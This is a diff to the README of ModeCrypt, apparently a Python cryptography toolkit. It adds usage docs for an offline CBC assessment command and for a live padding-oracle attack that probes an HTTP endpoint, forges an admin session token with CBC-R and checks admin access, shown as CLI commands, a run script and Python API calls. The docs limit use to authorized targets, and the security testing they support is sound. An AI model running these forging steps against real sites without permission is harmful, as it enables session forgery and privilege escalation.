@@ -17,6 +17,9 @@
 
 ---
 
+> **New here?** Read [HOW_TO_USE_CBC.md](HOW_TO_USE_CBC.md) for a beginner-friendly,
+> step-by-step guide to running the CBC padding-oracle demo.
+
 ## About
 
 **ModeCrypt** is a Python-based cryptography research and educational toolkit that combines cryptanalysis, cryptographic analysis, and attack simulation in one platform.
@@ -178,33 +181,195 @@ python -m venv .venv
 .venv\Scripts\activate
 ```
 
-### Install dependencies
+### Install ModeCrypt
 
 ```bash
-pip install -e ".[dev]"
+python -m pip install -e .
 ```
-
-*Installation instructions and dependencies will be updated as the project develops.*
 
 ## Usage
 
-ModeCrypt is planned to provide a command-line interface for accessing analysis and attack modules.
-
-Example of the intended command structure:
+Use `assess` to generate a session-token report for a website. The command uses the website URL as a label and evaluates evidence you supply locally.
 
 ```bash
-modecrypt --help
+modecrypt assess https://app.example.com --item session-token
 ```
+
+With only a URL, the report says the mode is `Unknown` and the result is `UNVERIFIED`.
+
+### CBC assessment
+
+Record findings from your application's configuration, code review, or approved QA checks in a local JSON file. For example, save this as `cbc-evidence.json`.
+
+```json
+{
+  "mode": "CBC",
+  "authenticated_before_decryption": true,
+  "uniform_decryption_errors": true,
+  "regular_user_denied_admin_access": false
+}
+```
+
+Use a verified admin-only action when recording the regular-user authorization check. Omit a field or set it to `null` when evidence is unavailable.
 
 ```bash
-modecrypt analyze --help
+modecrypt assess https://app.example.com --evidence cbc-evidence.json
 ```
+
+The example produces an overall `FAIL` because the regular-user authorization check failed. The report shows `PASS` when every check passes and `UNVERIFIED` when evidence is incomplete and no check fails. Modes with a review still in development show `PENDING`.
+
+### CBC attack core (authorized targets only)
+
+The quickest way to see the whole CBC attack run is the included script. It
+probes the endpoint, forges an admin token, verifies the admin page, and writes
+the report:
 
 ```bash
-modecrypt attack --help
+./run_cbc.sh
 ```
 
-*Commands shown here represent the planned interface and may not yet be available.*
+Run only one stage if you prefer:
+
+```bash
+./run_cbc.sh probe   # detect the padding oracle
+./run_cbc.sh forge   # forge and verify the token
+```
+
+The target, payload, cookie name, and verify marker are plain variables at the
+top of `run_cbc.sh`. Change those values for a different authorized target.
+
+The offline `assess` command never contacts the website. To check a specific
+endpoint you are authorized to test, create an `oracle.json` file describing how
+the application accepts and rejects a token:
+
+```json
+{
+  "url": "https://app.example.com/api/session/validate",
+  "method": "POST",
+  "token_location": "json",
+  "token_name": "token",
+  "token_encoding": "base64",
+  "accepted_status": [200],
+  "rejected_markers": ["invalid padding", "decryption failed"],
+  "delay": 0.1
+}
+```
+
+`token_location` supports `header`, `cookie`, `query`, `json`, and `body`.
+`body` requires a `body_template` containing the `{token}` placeholder.
+`token_encoding` supports `base64`, `base64url`, `hex`, and `raw`.
+
+Copy a session token from a request you made as a regular user, then probe the
+endpoint before attempting decryption:
+
+```bash
+modecrypt cbc probe oracle.json --token "<token>" --token-encoding base64 --authorized
+```
+
+To keep the token out of shell history, save it to a file and use
+`--token-file session.txt` instead of `--token`.
+
+A `PADDING_ORACLE` verdict means the endpoint reliably distinguishes valid and
+invalid padding. Do not continue on `NO_ORACLE` or `INCONCLUSIVE`. The probe
+prints the website, item, mode, objective, probe count, verdict, and the
+observed evidence.
+
+### Forge a token from the command line
+
+`cbc forge` encrypts a chosen plaintext with CBC-R, then optionally verifies it
+against a page that only an admin should see. You do not need the original
+session token for this step — only the confirmed oracle.
+
+```bash
+modecrypt cbc forge oracle.json \
+  --payload '{"admin":1}' \
+  --workers 16 \
+  --verify-url https://app.example.com/dashboard \
+  --cookie-name session \
+  --verify-marker "Admin Vault" \
+  --report cbc-attack-report.json \
+  --authorized
+```
+
+- `--payload` is the exact plaintext you want the application to decrypt.
+  `--payload-file` reads it from a file instead.
+- `--workers` sends oracle guesses in parallel. Keep it modest so you do not
+  overload the target.
+- `--verify-url` requests that page with the forged token in the named cookie.
+  `--verify-status` and `--verify-marker` define what "admin access" looks like
+  in the response.
+- `--report` writes a JSON report containing the website, item, mode, objective,
+  payload, forged token, observed evidence, and outcome.
+
+The command exits `0` on `SUCCESS` and `1` on `FAILED` or `UNVERIFIED`, and
+prints every observation it used. Without `--verify-url` it classifies the
+result from the oracle response alone: `200` is `SUCCESS`, `403` is `FAILED`,
+and anything else is `UNVERIFIED`.
+
+Full decryption and same-length field modification remain available as a Python
+API because the field to change is application-specific:
+
+```python
+from pathlib import Path
+
+from modecrypt.attacks.cbc.http_oracle import HttpOracleConfig, HttpPaddingOracle
+from modecrypt.attacks.cbc.padding_oracle import PaddingOracleAttack
+
+oracle = HttpPaddingOracle(
+    HttpOracleConfig.from_json_file(Path("oracle.json")),
+    authorized=True,
+)
+attack = PaddingOracleAttack(oracle, delay=0.1, workers=8)
+
+plaintext = attack.decrypt_token(token, unpad=True)
+# Change a same-length field, then re-encrypt:
+forged = attack.encrypt_token(modified, pad=True)
+```
+
+The token must start with the 16-byte IV. `PaddingOracleAttack.encrypt`
+implements CBC-R and can require thousands of oracle queries per block, so keep
+the request rate low and the scope small.
+
+A worked example against the authorized lab target, including the forged
+`{"admin":1}` cookie and the dashboard evidence, is saved in
+`cbc-attack-report.json`.
+
+The runner ties the objective and verification into one result:
+
+```python
+from modecrypt.attacks.cbc.runner import CbcAttackPlan, run_cbc_attack
+
+result = run_cbc_attack(
+    token,
+    oracle,
+    CbcAttackPlan(
+        objective="Regular user gains admin-only access",
+        transform=make_admin_plaintext,   # bytes -> bytes, same length preferred
+        verify=check_admin_action,        # forged token -> True/False/None
+    ),
+)
+print(result.status)     # SUCCESS, FAILED, or UNVERIFIED
+print(result.evidence)   # observed evidence for the report
+```
+
+Only test applications you own or have explicit written permission to assess.
+`HttpPaddingOracle` refuses to send any request unless `authorized=True` is
+passed.
+
+### Run tests
+
+```bash
+python -m unittest discover -s tests
+```
+
+When running from a source checkout without installing the package, set the
+source path first:
+
+```bash
+PYTHONPATH=src python -m unittest discover -s tests
+```
+
+`src/modecrypt/core/assessment.py` maps reported modes to their review functions. The CBC review lives in `src/modecrypt/attacks/cbc/review.py`.
 
 ## Development and Contribution
 
@@ -242,16 +407,16 @@ git checkout -b feature/cbc-padding-oracle
 
 ## Roadmap
 
-- [ ] Establish the project architecture.
+- [x] Establish the project architecture.
 - [ ] Develop the Cryptanalysis Engine.
-- [ ] Implement the CBC attack module.
+- [x] Implement the CBC attack module.
 - [ ] Implement the GCM attack modules.
 - [ ] Implement the CTR attack module.
 - [ ] Implement the ECB attack module.
 - [ ] Implement the CFB attack module.
 - [ ] Implement the OFB attack module.
 - [ ] Develop the command-line interface.
-- [ ] Add automated tests.
+- [x] Add automated tests.
 - [ ] Integrate analysis and attack modules.
 - [ ] Improve documentation and reporting.
 
